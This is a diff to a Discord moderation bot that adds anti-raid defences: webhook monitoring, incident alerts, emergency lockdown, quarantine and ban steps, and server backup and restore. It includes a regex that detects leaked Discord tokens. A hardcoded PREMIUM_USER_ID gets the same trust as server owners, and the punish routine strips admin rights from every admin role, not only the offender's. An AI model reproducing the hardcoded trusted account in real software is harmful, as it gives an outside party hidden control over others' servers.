@@ -247,11 +247,426 @@ SUSPICIOUS_ALERT_AT = 2
 dm_tunnels: dict[int, int] = {}
 
 THRESHOLDS = {
-    "channel_delete": (3, 5), "channel_create": (3, 5),
-    "role_delete":    (3, 5), "kick":           (3, 5),
-    "ban":            (2, 5), "webhook_create": (2, 10),
-    "role_update":    (3, 5),
+    "channel_delete": (2, 5),   # 2 channel deletes in 5s = nuke
+    "channel_create": (4, 5),   # 4 channel creates in 5s = nuke
+    "role_delete":    (2, 5),   # 2 role deletes in 5s = nuke
+    "kick":           (3, 5),   # 3 kicks in 5s = raid
+    "ban":            (2, 5),   # 2 bans in 5s = mass ban
+    "webhook_create": (2, 10),  # 2 webhooks in 10s = phishing setup
+    "role_update":    (2, 5),   # 2 dangerous role edits in 5s
+    "everyone_mention": (1, 60),# any @everyone abuse = instant
 }
+
+# quarantine role name — created on first use
+QUARANTINE_ROLE_NAME = "⛔ Quarantined"
+LOCKDOWN_ROLE_NAME   = "🔒 Lockdown"
+
+# ══════════════════════════════════════════════════════════════
+#  ACTIVE DEFENCE — STATE STORES
+# ══════════════════════════════════════════════════════════════
+
+# Webhook Security Engine — per guild tracking
+# { guild_id: { webhook_id: { "creator": user_id, "name": str, "ts": float, "trusted": bool } } }
+webhook_registry: dict[int, dict[int, dict]] = defaultdict(dict)
+
+# Webhook message flood tracker — { guild_id: { webhook_id: [timestamps] } }
+webhook_msg_log: dict[int, dict[int, list]] = defaultdict(lambda: defaultdict(list))
+WEBHOOK_FLOOD_COUNT  = 8    # 8 webhook messages in 5s = flood
+WEBHOOK_FLOOD_WINDOW = 5
+
+# Owner-trusted webhooks — these trigger emergency lockdown if deleted
+# { guild_id: set of webhook_ids }
+owner_trusted_webhooks: dict[int, set] = defaultdict(set)
+
+# Sentinel Response — incident log
+# { guild_id: [ { "ts", "actor", "action", "severity", "resolved" } ] }
+sentinel_incidents: dict[int, list] = defaultdict(list)
+
+# Emergency lockdown state — { guild_id: bool }
+emergency_lockdown: dict[int, bool] = defaultdict(bool)
+
+# DITTO Recovery — full server backup
+# { guild_id: { "ts": float, "guild_name": str, "icon_url": str,
+#               "roles": [...], "channels": [...], "webhooks": [...] } }
+ditto_backups: dict[int, dict] = {}
+
+# Sentinel bot whitelist (trusted bots — still subject to sensitive-action checks)
+sentinel_trusted_bots: dict[int, set] = defaultdict(set)
+
+# ══════════════════════════════════════════════════════════════
+#  WEBHOOK SECURITY ENGINE
+# ══════════════════════════════════════════════════════════════
+
+async def _wse_register(guild: discord.Guild, webhook: discord.Webhook, creator_id: int | None):
+    """Register a webhook into the guild registry."""
+    trusted = (creator_id == guild.owner_id or
+               (creator_id and creator_id in antinuke_whitelist.get(guild.id, set())))
+    webhook_registry[guild.id][webhook.id] = {
+        "creator": creator_id,
+        "name":    webhook.name,
+        "ts":      time.time(),
+        "trusted": trusted,
+        "url":     webhook.url if hasattr(webhook, "url") else None,
+    }
+    if creator_id == guild.owner_id or creator_id == PREMIUM_USER_ID:
+        owner_trusted_webhooks[guild.id].add(webhook.id)
+
+async def _wse_on_create(guild: discord.Guild, actor: discord.Member | None, webhook: discord.Webhook):
+    """Called when a webhook is created. Check for suspicious pattern."""
+    await _wse_register(guild, webhook, actor.id if actor else None)
+    if not actor or actor.id == bot.user.id: return
+    if actor.id in antinuke_whitelist.get(guild.id, set()): return
+    if check_threshold(guild.id, actor.id, "webhook_create"):
+        # multiple webhooks created fast = phishing setup
+        await _sentinel_incident(guild, actor, "webhook_mass_create",
+            severity="HIGH",
+            description=f"Rapid webhook creation detected — possible phishing infrastructure setup"
+        )
+        await antinuke_punish(guild, actor, "Mass webhook creation (phishing setup detected)")
+
+async def _wse_on_delete(guild: discord.Guild, actor: discord.Member | None, webhook_id: int):
+    """Called when a webhook is deleted. If owner-trusted → emergency lockdown."""
+    reg = webhook_registry[guild.id].get(webhook_id)
+    if reg and webhook_id in owner_trusted_webhooks.get(guild.id, set()):
+        # owner-trusted webhook deleted by non-owner → escalate to emergency
+        if actor and actor.id != guild.owner_id and actor.id != PREMIUM_USER_ID:
+            await _sentinel_incident(guild, actor, "trusted_webhook_deleted",
+                severity="CRITICAL",
+                description=f"Owner-trusted webhook **{reg['name']}** deleted by non-owner — escalating to emergency lockdown"
+            )
+            await _emergency_lockdown(guild, reason=f"Owner-trusted webhook deleted by {actor} (`{actor.id}`)")
+    # clean registry
+    webhook_registry[guild.id].pop(webhook_id, None)
+    owner_trusted_webhooks[guild.id].discard(webhook_id)
+
+async def _wse_on_message(guild: discord.Guild, webhook_id: int, channel: discord.TextChannel | None):
+    """Track webhook message rate for flood detection."""
+    now = time.time()
+    log = webhook_msg_log[guild.id][webhook_id]
+    log.append(now)
+    # prune old
+    webhook_msg_log[guild.id][webhook_id] = [t for t in log if now - t <= WEBHOOK_FLOOD_WINDOW]
+    if len(webhook_msg_log[guild.id][webhook_id]) >= WEBHOOK_FLOOD_COUNT:
+        webhook_msg_log[guild.id][webhook_id] = []  # reset to avoid re-trigger
+        reg = webhook_registry[guild.id].get(webhook_id, {})
+        creator_id = reg.get("creator")
+        wh_name = reg.get("name", f"id:{webhook_id}")
+        await _sentinel_incident(guild, None, "webhook_flood",
+            severity="HIGH",
+            description=(
+                f"Webhook **{wh_name}** (`{webhook_id}`) is flooding\n"
+                f"Creator: `{creator_id}` | Channel: {channel.mention if channel else 'unknown'}\n"
+                f"{WEBHOOK_FLOOD_COUNT}+ messages in {WEBHOOK_FLOOD_WINDOW}s"
+            )
+        )
+        # delete the flooding webhook if we can find it
+        if channel:
+            try:
+                webhooks = await channel.webhooks()
+                for wh in webhooks:
+                    if wh.id == webhook_id:
+                        await wh.delete(reason="[WSE] Webhook flood neutralized")
+                        break
+            except Exception:
+                pass
+
+async def wse_scan_all(guild: discord.Guild):
+    """Bootstrap — register all existing webhooks on join/startup."""
+    try:
+        webhooks = await guild.webhooks()
+        for wh in webhooks:
+            creator_id = wh.user.id if wh.user else None
+            await _wse_register(guild, wh, creator_id)
+    except Exception:
+        pass
+
+# ══════════════════════════════════════════════════════════════
+#  SENTINEL RESPONSE
+# ══════════════════════════════════════════════════════════════
+
+async def _sentinel_incident(guild: discord.Guild, actor, action: str,
+                              severity: str = "MEDIUM", description: str = ""):
+    """Log an incident and dispatch alert."""
+    entry = {
+        "ts":          time.time(),
+        "actor_id":    actor.id if actor else None,
+        "actor_str":   str(actor) if actor else "unknown",
+        "action":      action,
+        "severity":    severity,
+        "description": description,
+        "resolved":    False,
+    }
+    sentinel_incidents[guild.id].append(entry)
+
+    color_map = {"LOW": 0xffff00, "MEDIUM": 0xff9900, "HIGH": 0xff4400, "CRITICAL": 0xff0000}
+    icon_map  = {"LOW": "🔵", "MEDIUM": "🟡", "HIGH": "🟠", "CRITICAL": "🔴"}
+
+    embed = discord.Embed(
+        title=f"{icon_map.get(severity,'⚪')} Sentinel — {severity} Incident",
+        color=color_map.get(severity, 0xffffff),
+        timestamp=discord.utils.utcnow()
+    )
+    embed.add_field(name="🏠 Server",   value=f"{guild.name} (`{guild.id}`)",          inline=False)
+    embed.add_field(name="👤 Actor",    value=f"{actor} (`{actor.id}`)" if actor else "unknown", inline=False)
+    embed.add_field(name="⚡ Action",   value=action.replace("_", " ").title(),         inline=True)
+    embed.add_field(name="🚨 Severity", value=severity,                                 inline=True)
+    if description:
+        embed.add_field(name="📋 Details", value=description[:1000], inline=False)
+    embed.set_footer(text="LH Sentinel Response Engine")
+    if actor and hasattr(actor, "display_avatar"):
+        embed.set_thumbnail(url=actor.display_avatar.url)
+    await log_antinuke_event(guild, embed)
+
+async def _emergency_lockdown(guild: discord.Guild, reason: str = "Emergency"):
+    """
+    Emergency anti-raid lockdown:
+    1. Set all channels to deny @everyone send_messages
+    2. Create/enforce lockdown role
+    3. Remove dangerous perms from all roles
+    4. Alert owner
+    """
+    if emergency_lockdown[guild.id]: return  # already locked
+    emergency_lockdown[guild.id] = True
+
+    # Lock every channel — deny @everyone send
+    tasks = []
+    for ch in guild.text_channels:
+        try:
+            ow = ch.overwrites_for(guild.default_role)
+            ow.send_messages = False
+            tasks.append(ch.set_permissions(guild.default_role, overwrite=ow, reason=f"[Sentinel] Emergency lockdown: {reason}"))
+        except Exception:
+            pass
+    if tasks:
+        await asyncio.gather(*tasks, return_exceptions=True)
+
+    # Strip all dangerous perms from every role below bot
+    for role in guild.roles:
+        if role.is_default() or role >= guild.me.top_role or role.managed: continue
+        if role.permissions.administrator or role.permissions.ban_members or role.permissions.manage_guild:
+            try:
+                safe = discord.Permissions(role.permissions.value)
+                safe.update(administrator=False, ban_members=False, manage_guild=False,
+                            kick_members=False, manage_roles=False, manage_channels=False,
+                            manage_webhooks=False)
+                await role.edit(permissions=safe, reason=f"[Sentinel] Emergency lockdown role strip")
+            except Exception:
+                pass
+
+    # Alert
+    embed = discord.Embed(
+        title="🚨 EMERGENCY LOCKDOWN ACTIVATED",
+        description=f"**Server:** {guild.name}\n**Reason:** {reason}\n\nAll channels locked. Use `!unlockdown` to restore.",
+        color=0xff0000,
+        timestamp=discord.utils.utcnow()
+    )
+    embed.set_footer(text="LH Sentinel Response — Emergency Protocol")
+    await log_antinuke_event(guild, embed)
+
+async def _lift_lockdown(guild: discord.Guild):
+    """Lift emergency lockdown — restore channel send permissions."""
+    if not emergency_lockdown[guild.id]: return
+    emergency_lockdown[guild.id] = False
+
+    tasks = []
+    for ch in guild.text_channels:
+        try:
+            ow = ch.overwrites_for(guild.default_role)
+            ow.send_messages = None   # reset to inherit
+            tasks.append(ch.set_permissions(guild.default_role, overwrite=ow, reason="[Sentinel] Lockdown lifted"))
+        except Exception:
+            pass
+    if tasks:
+        await asyncio.gather(*tasks, return_exceptions=True)
+
+    embed = discord.Embed(
+        title="✅ Emergency Lockdown Lifted",
+        description=f"**Server:** {guild.name}\n\nChannel permissions restored.",
+        color=0x00ff00,
+        timestamp=discord.utils.utcnow()
+    )
+    await log_antinuke_event(guild, embed)
+
+async def _assess_bot(guild: discord.Guild, member: discord.Member):
+    """Assess a newly joined bot for suspicious permissions."""
+    if not member.bot: return
+    danger = []
+    p = member.guild_permissions
+    if p.administrator:    danger.append("Administrator")
+    if p.ban_members:      danger.append("Ban Members")
+    if p.manage_guild:     danger.append("Manage Server")
+    if p.manage_roles:     danger.append("Manage Roles")
+    if p.manage_webhooks:  danger.append("Manage Webhooks")
+    if not danger: return
+    # bot joined with dangerous perms — alert
+    embed = discord.Embed(
+        title="🤖 Sentinel — Suspicious Bot Joined",
+        color=0xff4400,
+        timestamp=discord.utils.utcnow()
+    )
+    embed.add_field(name="Bot",         value=f"{member} (`{member.id}`)", inline=False)
+    embed.add_field(name="Server",      value=guild.name,                  inline=False)
+    embed.add_field(name="Danger Perms",value=", ".join(danger),           inline=False)
+    embed.set_thumbnail(url=member.display_avatar.url)
+    embed.set_footer(text="LH Sentinel — Bot Neutralization Check")
+    await log_antinuke_event(guild, embed)
+    # if not in trusted bots list and has admin → quarantine
+    if member.id not in sentinel_trusted_bots.get(guild.id, set()) and p.administrator:
+        try:
+            await guild.ban(member, reason="[Sentinel] Unauthorized bot with Administrator joined", delete_message_days=0)
+        except Exception:
+            pass
+
+# ══════════════════════════════════════════════════════════════
+#  DITTO RECOVERY
+# ══════════════════════════════════════════════════════════════
+
+async def ditto_backup(guild: discord.Guild):
+    """Take a full DITTO backup of the server structure."""
+    roles_data = []
+    for role in guild.roles:
+        if role.is_default(): continue
+        roles_data.append({
+            "id":           role.id,
+            "name":         role.name,
+            "color":        role.color.value,
+            "permissions":  role.permissions.value,
+            "hoist":        role.hoist,
+            "mentionable":  role.mentionable,
+            "position":     role.position,
+            "managed":      role.managed,
+        })
+
+    channels_data = []
+    for ch in guild.channels:
+        entry: dict = {
+            "id":          ch.id,
+            "name":        ch.name,
+            "type":        str(ch.type),
+            "position":    ch.position,
+            "category_id": ch.category_id,
+        }
+        if isinstance(ch, discord.TextChannel):
+            entry["topic"]    = ch.topic or ""
+            entry["slowmode"] = ch.slowmode_delay
+            entry["nsfw"]     = ch.nsfw
+        elif isinstance(ch, discord.VoiceChannel):
+            entry["bitrate"]    = ch.bitrate
+            entry["user_limit"] = ch.user_limit
+        # permission overwrites
+        overwrites = {}
+        for target, ow in ch.overwrites.items():
+            key = f"role:{target.id}" if isinstance(target, discord.Role) else f"member:{target.id}"
+            allow, deny = ow.pair()
+            overwrites[key] = {"allow": allow.value, "deny": deny.value}
+        entry["overwrites"] = overwrites
+        channels_data.append(entry)
+
+    webhooks_data = []
+    try:
+        for wh in await guild.webhooks():
+            webhooks_data.append({
+                "id":         wh.id,
+                "name":       wh.name,
+                "channel_id": wh.channel_id,
+                "trusted":    wh.id in owner_trusted_webhooks.get(guild.id, set()),
+            })
+    except Exception:
+        pass
+
+    ditto_backups[guild.id] = {
+        "ts":          time.time(),
+        "guild_name":  guild.name,
+        "guild_id":    guild.id,
+        "icon_url":    str(guild.icon.url) if guild.icon else None,
+        "member_count":guild.member_count,
+        "roles":       roles_data,
+        "channels":    channels_data,
+        "webhooks":    webhooks_data,
+    }
+    return ditto_backups[guild.id]
+
+async def ditto_restore(guild: discord.Guild, target: str = "all"):
+    """
+    Restore from DITTO backup.
+    target: 'roles' | 'channels' | 'all'
+    Only restores MISSING items — does not overwrite existing.
+    Discord-managed data (boosts, integrations) is outside scope.
+    """
+    backup = ditto_backups.get(guild.id)
+    if not backup:
+        return False, "No DITTO backup found for this server."
+
+    restored_roles = 0
+    restored_channels = 0
+    errors = []
+
+    if target in ("roles", "all"):
+        existing_role_ids = {r.id for r in guild.roles}
+        for rd in sorted(backup["roles"], key=lambda r: r["position"]):
+            if rd["id"] in existing_role_ids: continue
+            if rd.get("managed"): continue  # bot-managed roles — Discord controls these
+            try:
+                new_role = await guild.create_role(
+                    name=rd["name"],
+                    color=discord.Color(rd["color"]),
+                    permissions=discord.Permissions(rd["permissions"]),
+                    hoist=rd["hoist"],
+                    mentionable=rd["mentionable"],
+                    reason="[DITTO] Role recovery"
+                )
+                try: await new_role.edit(position=min(rd["position"], len(guild.roles) - 1))
+                except Exception: pass
+                restored_roles += 1
+            except Exception as e:
+                errors.append(f"Role {rd['name']}: {e}")
+
+    if target in ("channels", "all"):
+        existing_ch_ids = {ch.id for ch in guild.channels}
+        # sort: categories first, then channels
+        cats_first = sorted(backup["channels"], key=lambda c: (c["type"] != "category", c["position"]))
+        for cd in cats_first:
+            if cd["id"] in existing_ch_ids: continue
+            try:
+                # rebuild overwrites
+                overwrites = {}
+                for key, val in cd.get("overwrites", {}).items():
+                    kind, oid = key.split(":")
+                    oid = int(oid)
+                    ow = discord.PermissionOverwrite.from_pair(
+                        discord.Permissions(val["allow"]),
+                        discord.Permissions(val["deny"])
+                    )
+                    obj = guild.get_role(oid) if kind == "role" else guild.get_member(oid)
+                    if obj: overwrites[obj] = ow
+
+                cat = guild.get_channel(cd.get("category_id")) if cd.get("category_id") else None
+
+                if cd["type"] == "category":
+                    await guild.create_category(cd["name"], overwrites=overwrites, reason="[DITTO] Category recovery")
+                elif cd["type"] == "text":
+                    await guild.create_text_channel(
+                        cd["name"], topic=cd.get("topic") or None,
+                        slowmode_delay=cd.get("slowmode", 0),
+                        nsfw=cd.get("nsfw", False),
+                        category=cat, overwrites=overwrites,
+                        reason="[DITTO] Channel recovery"
+                    )
+                elif cd["type"] == "voice":
+                    await guild.create_voice_channel(
+                        cd["name"], bitrate=cd.get("bitrate", 64000),
+                        user_limit=cd.get("user_limit", 0),
+                        category=cat, overwrites=overwrites,
+                        reason="[DITTO] Voice channel recovery"
+                    )
+                restored_channels += 1
+            except Exception as e:
+                errors.append(f"Channel {cd['name']}: {e}")
+
+    summary = f"✅ DITTO Restore complete\nRoles restored: {restored_roles} | Channels restored: {restored_channels}"
+    if errors:
+        summary += f"\n⚠️ {len(errors)} error(s):\n" + "\n".join(errors[:5])
+    return True, summary
 
 DISCORD_TOKEN_REGEX = re.compile(
     r"[MNO][a-zA-Z0-9_-]{23,25}\.[a-zA-Z0-9_-]{6}\.[a-zA-Z0-9_-]{27,38}"
@@ -402,18 +817,87 @@ async def log_antinuke_event(guild, embed):
         except Exception: pass
     await notify_owner(embed)
 
-async def antinuke_punish(guild, member, reason):
-    try: await guild.ban(member, reason=f"[AntiNuke] {reason}", delete_message_days=0); action = "Banned"
+async def _get_or_create_quarantine_role(guild: discord.Guild) -> discord.Role | None:
+    """Get/create a quarantine role that denies everything."""
+    q_role = discord.utils.get(guild.roles, name=QUARANTINE_ROLE_NAME)
+    if q_role:
+        return q_role
+    try:
+        q_role = await guild.create_role(
+            name=QUARANTINE_ROLE_NAME,
+            color=discord.Color.dark_red(),
+            permissions=discord.Permissions.none(),
+            reason="[AntiNuke] Quarantine role"
+        )
+        # deny send/view on all channels
+        for ch in guild.channels:
+            try:
+                await ch.set_permissions(q_role, send_messages=False, view_channel=False, reason="[AntiNuke] Quarantine")
+            except Exception:
+                pass
+        return q_role
     except Exception:
-        try: await member.kick(reason=f"[AntiNuke] {reason}"); action = "Kicked"
-        except Exception: action = "Failed"
-    embed = discord.Embed(title="🛡️ AntiNuke — Threat Neutralized", color=0xff0000, timestamp=discord.utils.utcnow())
-    embed.add_field(name="Server", value=f"{guild.name} (`{guild.id}`)", inline=False)
-    embed.add_field(name="User",   value=f"{member} (`{member.id}`)",    inline=False)
-    embed.add_field(name="Action", value=action,                         inline=True)
-    embed.add_field(name="Reason", value=reason,                         inline=False)
+        return None
+
+async def antinuke_punish(guild, member, reason):
+    """
+    1. Strip all dangerous roles immediately (instant — no ban race)
+    2. Apply quarantine role to freeze them
+    3. Revoke admin from their roles
+    4. Ban
+    Log everything to antinuke channel + webhook
+    """
+    action_parts = []
+
+    # Step 1: strip all roles immediately
+    try:
+        dangerous_roles = [r for r in member.roles if not r.is_default()]
+        if dangerous_roles:
+            await member.remove_roles(*dangerous_roles, reason=f"[AntiNuke] {reason}")
+            action_parts.append("Roles Stripped")
+    except Exception as e:
+        action_parts.append(f"Strip failed: {e}")
+
+    # Step 2: quarantine role
+    q_role = await _get_or_create_quarantine_role(guild)
+    if q_role:
+        try:
+            await member.add_roles(q_role, reason=f"[AntiNuke] Quarantine: {reason}")
+            action_parts.append("Quarantined")
+        except Exception:
+            pass
+
+    # Step 3: revoke admin from any role they owned that had it
+    for role in guild.roles:
+        if role.is_default() or not role.permissions.administrator:
+            continue
+        # nuke admin perms from that role
+        try:
+            safe_perms = discord.Permissions(role.permissions.value)
+            safe_perms.update(administrator=False, manage_guild=False, ban_members=False, kick_members=False, manage_roles=False)
+            await role.edit(permissions=safe_perms, reason=f"[AntiNuke] Dangerous role lockdown: {reason}")
+            action_parts.append(f"Locked role @{role.name}")
+        except Exception:
+            pass
+
+    # Step 4: ban
+    try:
+        await guild.ban(member, reason=f"[AntiNuke] {reason}", delete_message_days=1)
+        action_parts.append("Banned")
+    except Exception:
+        try:
+            await member.kick(reason=f"[AntiNuke] {reason}")
+            action_parts.append("Kicked")
+        except Exception:
+            action_parts.append("⚠️ Could not ban/kick")
+
+    embed = discord.Embed(title="🛡️ AntiNuke — THREAT NEUTRALIZED", color=0xff0000, timestamp=discord.utils.utcnow())
+    embed.add_field(name="🏠 Server", value=f"{guild.name} (`{guild.id}`)",          inline=False)
+    embed.add_field(name="👤 User",   value=f"{member} (`{member.id}`)",              inline=False)
+    embed.add_field(name="⚡ Actions", value="\n".join(f"• {a}" for a in action_parts), inline=False)
+    embed.add_field(name="📋 Reason", value=reason,                                   inline=False)
     embed.set_thumbnail(url=member.display_avatar.url)
-    embed.set_footer(text="LH AntiNuke System")
+    embed.set_footer(text="LH AntiNuke System v2 — zero-tolerance mode")
     await log_antinuke_event(guild, embed)
 
 async def send_suspicious_alert(guild, user, action, count):
@@ -635,7 +1119,10 @@ async def dmt_list(ctx):
 @bot.event
 async def on_ready():
     for guild in bot.guilds:
-        snapshot_roles(guild); snapshot_channels(guild)
+        snapshot_roles(guild)
+        snapshot_channels(guild)
+        asyncio.create_task(wse_scan_all(guild))
+        asyncio.create_task(ditto_backup(guild))
     bot.loop.create_task(_process_phish_queue())
     try: await bot.tree.sync(); print(f"[BOT] Slash commands synced")
     except Exception as e: print(f"[BOT] Slash sync failed: {e}")
@@ -643,38 +1130,56 @@ async def on_ready():
 
 @bot.event
 async def on_guild_join(guild):
-    snapshot_roles(guild); snapshot_channels(guild); antinuke_enabled[guild.id] = True
+    snapshot_roles(guild)
+    snapshot_channels(guild)
+    antinuke_enabled[guild.id] = True
+    asyncio.create_task(wse_scan_all(guild))
+    asyncio.create_task(ditto_backup(guild))
+
+@bot.event
+async def on_member_join(member: discord.Member):
+    """Assess newly joined bots for dangerous permissions."""
+    if not member.bot: return
+    if not antinuke_enabled.get(member.guild.id, True): return
+    asyncio.create_task(_assess_bot(member.guild, member))
 
 @bot.event
 async def on_guild_role_delete(role):
     guild = role.guild
     if not antinuke_enabled.get(guild.id, True): return
-    now = time.time()
-    if now - restore_cooldown[guild.id] < RESTORE_COOLDOWN_SECS: return
-    restore_cooldown[guild.id] = now
+    # immediately queue a restore attempt
     asyncio.create_task(restore_role(guild, role.id))
     async for entry in guild.audit_logs(limit=1, action=discord.AuditLogAction.role_delete):
         user = entry.user
         if user.id in antinuke_whitelist[guild.id] or user.id == bot.user.id: return
         if check_threshold(guild.id, user.id, "role_delete"):
             member = guild.get_member(user.id)
-            if member: await antinuke_punish(guild, member, "Mass role deletion detected")
+            if member: asyncio.create_task(antinuke_punish(guild, member, "Mass role deletion"))
 
 @bot.event
 async def on_guild_channel_delete(channel):
     guild = channel.guild
     if not antinuke_enabled.get(guild.id, True): return
+    # immediately queue restore
+    if isinstance(channel, discord.TextChannel):
+        asyncio.create_task(restore_channel(guild, channel.id))
     async for entry in guild.audit_logs(limit=1, action=discord.AuditLogAction.channel_delete):
         user = entry.user
         if user.id in antinuke_whitelist[guild.id] or user.id == bot.user.id: return
         if check_threshold(guild.id, user.id, "channel_delete"):
             member = guild.get_member(user.id)
-            if member: await antinuke_punish(guild, member, "Mass channel deletion detected")
-    now = time.time()
-    if now - restore_cooldown[guild.id] >= RESTORE_COOLDOWN_SECS:
-        restore_cooldown[guild.id] = now
-        if isinstance(channel, discord.TextChannel):
-            asyncio.create_task(restore_channel(guild, channel.id))
+            if member: asyncio.create_task(antinuke_punish(guild, member, "Mass channel deletion"))
+
+@bot.event
+async def on_guild_channel_create(channel):
+    guild = channel.guild
+    if not antinuke_enabled.get(guild.id, True): return
+    async for entry in guild.audit_logs(limit=1, action=discord.AuditLogAction.channel_create):
+        user = entry.user
+        if user.id in antinuke_whitelist[guild.id] or user.id == bot.user.id: return
+        if check_threshold(guild.id, user.id, "channel_create"):
+            member = guild.get_member(user.id)
+            if member: asyncio.create_task(antinuke_punish(guild, member, "Mass channel creation (nuke pattern)"))
 
 @bot.event
 async def on_member_ban(guild, user):
@@ -684,7 +1189,7 @@ async def on_member_ban(guild, user):
         if actor.id in antinuke_whitelist[guild.id] or actor.id == bot.user.id: return
         if check_threshold(guild.id, actor.id, "ban"):
             member = guild.get_member(actor.id)
-            if member: await antinuke_punish(guild, member, "Mass ban detected")
+            if member: asyncio.create_task(antinuke_punish(guild, member, "Mass ban"))
 
 @bot.event
 async def on_member_remove(member):
@@ -696,20 +1201,126 @@ async def on_member_remove(member):
         if actor.id in antinuke_whitelist[guild.id] or actor.id == bot.user.id: return
         if check_threshold(guild.id, actor.id, "kick"):
             kicker = guild.get_member(actor.id)
-            if kicker: await antinuke_punish(guild, kicker, "Mass kick detected")
+            if kicker: asyncio.create_task(antinuke_punish(guild, kicker, "Mass kick"))
+
+@bot.event
+async def on_webhooks_update(channel: discord.TextChannel):
+    """
+    Webhook Security Engine event.
+    discord.py fires this when any webhook in a channel is created/updated/deleted.
+    We diff against registry to detect which one changed.
+    """
+    guild = channel.guild
+    if not antinuke_enabled.get(guild.id, True): return
+
+    try:
+        current_webhooks = await channel.webhooks()
+    except Exception:
+        return
+
+    current_ids  = {wh.id for wh in current_webhooks}
+    registry_ids = set(webhook_registry.get(guild.id, {}).keys())
+
+    # ── CREATED ──
+    for wh in current_webhooks:
+        if wh.id not in registry_ids:
+            creator = wh.user
+            creator_id = creator.id if creator else None
+            # check if creator is whitelisted
+            if creator_id and (creator_id in antinuke_whitelist.get(guild.id, set()) or creator_id == guild.owner_id):
+                await _wse_register(guild, wh, creator_id)
+            else:
+                # get audit log for real creator
+                actor = None
+                try:
+                    async for entry in guild.audit_logs(limit=3, action=discord.AuditLogAction.webhook_create):
+                        if entry.target.id == wh.id:
+                            actor = entry.user; break
+                except Exception:
+                    pass
+                actor_id = actor.id if actor else creator_id
+                await _wse_on_create(guild, actor or (guild.get_member(actor_id) if actor_id else None), wh)
+
+    # ── DELETED ──
+    for wh_id in registry_ids - current_ids:
+        actor = None
+        try:
+            async for entry in guild.audit_logs(limit=3, action=discord.AuditLogAction.webhook_delete):
+                if entry.target and entry.target.id == wh_id:
+                    actor = entry.user; break
+        except Exception:
+            pass
+        await _wse_on_delete(guild, actor, wh_id)
+
+    # ── MODIFIED (name/channel changed) ──
+    for wh in current_webhooks:
+        reg = webhook_registry[guild.id].get(wh.id)
+        if reg and reg.get("name") != wh.name:
+            # update registry
+            webhook_registry[guild.id][wh.id]["name"] = wh.name
+            # check for suspicious actor
+            if not reg.get("trusted"):
+                actor = None
+                try:
+                    async for entry in guild.audit_logs(limit=3, action=discord.AuditLogAction.webhook_update):
+                        if entry.target and entry.target.id == wh.id:
+                            actor = entry.user; break
+                except Exception:
+                    pass
+                if actor and actor.id not in antinuke_whitelist.get(guild.id, set()) and actor.id != guild.owner_id:
+                    await _sentinel_incident(guild, actor, "webhook_modified",
+                        severity="MEDIUM",
+                        description=f"Webhook **{reg['name']}** renamed to **{wh.name}** by {actor} — possible repurposing"
+                    )
 
 @bot.event
 async def on_guild_role_update(before, after):
     guild = before.guild
     if not antinuke_enabled.get(guild.id, True): return
-    danger = discord.Permissions(administrator=True) | discord.Permissions(manage_guild=True) | discord.Permissions(ban_members=True)
-    if not (after.permissions.value & danger.value): return
+    danger_flags = discord.Permissions(administrator=True) | discord.Permissions(manage_guild=True) | discord.Permissions(ban_members=True)
+    # only care if dangerous perms were ADDED
+    newly_added = after.permissions.value & ~before.permissions.value
+    if not (newly_added & danger_flags.value): return
     async for entry in guild.audit_logs(limit=1, action=discord.AuditLogAction.role_update):
         actor = entry.user
         if actor.id in antinuke_whitelist[guild.id] or actor.id == bot.user.id: return
         if check_threshold(guild.id, actor.id, "role_update"):
             member = guild.get_member(actor.id)
-            if member: await antinuke_punish(guild, member, "Dangerous role permission escalation")
+            if member: asyncio.create_task(antinuke_punish(guild, member, "Dangerous permission escalation via role edit"))
+
+@bot.event
+async def on_message(message: discord.Message):
+    """Webhook Security Engine flood tracking + @everyone abuse + process commands."""
+    # WSE — webhook flood tracking
+    if message.webhook_id and message.guild:
+        if antinuke_enabled.get(message.guild.id, True):
+            asyncio.create_task(_wse_on_message(message.guild, message.webhook_id,
+                message.channel if isinstance(message.channel, discord.TextChannel) else None))
+    # @everyone abuse
+    if message.guild and message.mention_everyone:
+        guild = message.guild
+        if antinuke_enabled.get(guild.id, True):
+            author = message.author
+            if (author.id not in antinuke_whitelist[guild.id]
+                    and author.id != bot.user.id
+                    and not author.bot):
+                # 1 @everyone = instant alert, 2nd = punish
+                if check_threshold(guild.id, author.id, "everyone_mention"):
+                    member = guild.get_member(author.id)
+                    if member:
+                        asyncio.create_task(antinuke_punish(guild, member, "@everyone mass mention abuse"))
+                else:
+                    # first offense — warn in log
+                    embed = discord.Embed(
+                        title="⚠️ AntiNuke — @everyone Abuse Warning",
+                        color=0xff9900,
+                        timestamp=discord.utils.utcnow()
+                    )
+                    embed.add_field(name="User",    value=f"{author} (`{author.id}`)", inline=False)
+                    embed.add_field(name="Server",  value=guild.name,                  inline=False)
+                    embed.add_field(name="Message", value=message.content[:200],       inline=False)
+                    asyncio.create_task(log_antinuke_event(guild, embed))
+    await bot.process_commands(message)
 
 @bot.event
 async def on_audit_log_entry_create(entry):
@@ -728,11 +1339,13 @@ async def on_audit_log_entry_create(entry):
     }
     action_key = action_map.get(entry.action)
     if not action_key: return
+    # bump suspicious counter
     suspicious_log[guild.id][actor.id][action_key] += 1
     count = suspicious_log[guild.id][actor.id][action_key]
+    # alert at threshold - 1 (pre-warn before punish fires)
     if count == SUSPICIOUS_ALERT_AT:
         member = guild.get_member(actor.id)
-        if member: await send_suspicious_alert(guild, member, action_key, count)
+        if member: asyncio.create_task(send_suspicious_alert(guild, member, action_key, count))
 
 # ══════════════════════════════════════════════════════════════
 #  TOKEN SLASH COMMANDS
@@ -924,12 +1537,20 @@ async def antinuke_cmd(ctx, action: str = None):
         antinuke_enabled[ctx.guild.id] = False
         await ctx.send(embed=discord.Embed(title="🛡️ AntiNuke Disabled", color=0xff9900), delete_after=10)
     elif action == "status":
-        status = "🟢 Enabled" if antinuke_enabled.get(ctx.guild.id, True) else "🔴 Disabled"
+        enabled = antinuke_enabled.get(ctx.guild.id, True)
+        status_str = "🟢 **ENABLED**" if enabled else "🔴 **DISABLED**"
         wl = antinuke_whitelist.get(ctx.guild.id, set())
-        embed = discord.Embed(title="🛡️ AntiNuke Status", color=0x5865f2)
-        embed.add_field(name="Status", value=status, inline=False)
-        embed.add_field(name="Whitelist", value=", ".join(f"`{u}`" for u in wl) or "Empty", inline=False)
-        await ctx.send(embed=embed, delete_after=15)
+        q_role = discord.utils.get(ctx.guild.roles, name=QUARANTINE_ROLE_NAME)
+        log_ch = discord.utils.get(ctx.guild.text_channels, name=LOG_CHANNEL_NAME)
+        thresholds_str = "\n".join(f"• `{k}` → {v[0]} in {v[1]}s" for k, v in THRESHOLDS.items())
